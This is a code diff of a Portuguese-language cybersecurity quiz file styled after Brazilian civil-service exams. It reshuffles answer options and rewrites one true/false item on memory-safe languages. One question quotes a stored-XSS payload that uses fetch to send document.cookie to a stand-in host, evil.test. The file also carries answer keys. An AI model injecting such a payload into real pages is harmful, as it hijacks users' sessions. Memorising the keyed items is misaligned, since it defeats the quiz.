@@ -58,9 +58,9 @@ export const postDiagramPtBr: PostDiagramTranslation = {
       "question": "Um analista de banco clicou em um link de e-mail corporativo falso (spear phishing) idêntico ao portal interno e informou usuário, senha e código TOTP de 6 dígitos em um proxy reverso controlado pelo atacante (Adversary-in-the-Middle), que capturou o cookie de sessão autenticado. Qual mecanismo de autenticação mitiga estruturalmente esse tipo de phishing por estar vinculado criptograficamente ao domínio legítimo?",
       "options": [
         "Aumento do tamanho da senha para 10 caracteres",
-        "Chave de segurança FIDO2 / WebAuthn (Passkeys)",
-        "Envio do código OTP por SMS",
         "Habilitação de ICMP Echo no firewall",
+        "Envio do código OTP por SMS",
+        "Chave de segurança FIDO2 / WebAuthn (Passkeys)",
         "Troca do switch Layer 2 por Hub"
       ],
       "explanation": "FIDO2/WebAuthn assina o desafio incluindo a origem (RP ID / domínio) validada pelo navegador, impedindo que um domínio de phishing reutilize a resposta criptográfica."
@@ -68,8 +68,8 @@ export const postDiagramPtBr: PostDiagramTranslation = {
     "atk-fgv-3": {
       "question": "Em uma aplicação web bancária em Java, um campo de comentário é salvo no banco de dados e posteriormente exibido na tela de atendimento de outros operadores sem escape HTML. Um atacante inseriu `<script>fetch('https://evil.test/?c='+document.cookie)</script>`, sequestrando sessões de operadores. Esse ataque e duas defesas eficazes são:",
       "options": [
-        "SQL Injection; Prepared Statements e índice B-Tree",
         "XSS Armazenado (Stored XSS); escape contextual na saída e cookie de sessão com flag HttpOnly + CSP",
+        "SQL Injection; Prepared Statements e índice B-Tree",
         "Buffer Overflow; ASLR e Stack Canaries",
         "ARP Spoofing; Dynamic ARP Inspection e DHCP Snooping",
         "UDP Flood; Anycast e scrubbing center"
@@ -79,20 +79,20 @@ export const postDiagramPtBr: PostDiagramTranslation = {
     "atk-fgv-4": {
       "question": "Um serviço crítico em C++ recebeu entrada de rede sem verificação de comprimento e sofreu sobrescrita do endereço de retorno na pilha (stack), permitindo redirecionar o fluxo de execução. Além da correção do código com verificação de limites, quais proteções de compilação/SO dificultam a exploração desse tipo de falha?",
       "options": [
-        "ASLR (Address Space Layout Randomization), DEP/NX (pilha não executável) e Stack Canaries",
+        "DNSSEC e BGP RPKI",
         "SPF, DKIM e DMARC",
         "NAT, PAT e DHCP Snooping",
         "Prepared Statements e CORS",
-        "DNSSEC e BGP RPKI"
+        "ASLR (Address Space Layout Randomization), DEP/NX (pilha não executável) e Stack Canaries"
       ],
       "explanation": "ASLR randomiza endereços de memória, DEP/NX marca a stack como não executável e Stack Canaries detectam corrupção da pilha antes do retorno da função."
     },
     "atk-fgv-5": {
       "question": "Um portal governamental sofreu ataque DDoS volumétrico por amplificação DNS/NTP utilizando IP Spoofing, saturando completamente o link de entrada da instituição antes mesmo de os pacotes alcançarem o firewall local. Por que o rate limiting configurado apenas no firewall interno não resolveu o incidente?",
       "options": [
-        "Porque o rate limiting local só atua após o tráfego já ter congestionado o enlace de acesso; a mitigação exige centro de limpeza (scrubbing) upstream / Anycast e filtragem de origem (BCP 38) na rede",
-        "Porque DNS utiliza apenas TCP porta 80",
         "Porque firewalls não processam pacotes IPv4",
+        "Porque DNS utiliza apenas TCP porta 80",
+        "Porque o rate limiting local só atua após o tráfego já ter congestionado o enlace de acesso; a mitigação exige centro de limpeza (scrubbing) upstream / Anycast e filtragem de origem (BCP 38) na rede",
         "Porque IP Spoofing só ocorre na camada de enlace Ethernet",
         "Porque UDP não possui cabeçalho IP"
       ],
@@ -163,12 +163,12 @@ export const postDiagramPtBr: PostDiagramTranslation = {
       "explanation": "Certo. BCP 38 / uRPF valida se o IP de origem é consistente com a sub-rede esperada naquela interface, barrando tráfego com origem forjada."
     },
     "atk-ceb-9": {
-      "question": "(Inédita — Cebraspe) Linguagens memory-safe como Rust e Java reduzem drasticamente a ocorrência de Buffer Overflow em comparação com C/C++ por realizarem verificação automática de limites e gestão segura de memória.",
+      "question": "[CEBRASPE] Linguagens memory-safe como Rust e Java aumentam a incidência de Buffer Overflow em comparação com C/C++ por exigirem manipulação manual direta de ponteiros sem verificação de limites.",
       "options": [
         "Certo",
         "Errado"
       ],
-      "explanation": "Certo. A verificação automática de limites (bounds checking) elimina a classe tradicional de estouro de buffer presente em ponteiros crus de C/C++."
+      "explanation": "ERRADO. Linguagens memory-safe realizam verificação automática de limites (bounds checking) e gerenciamento seguro de memória, reduzindo drasticamente Buffer Overflows."
     },
     "atk-ceb-10": {
       "question": "(Inédita — Cebraspe) A implantação de um Web Application Firewall (WAF) na borda elimina por completo a necessidade de corrigir consultas SQL concatenadas no código-fonte da aplicação.",
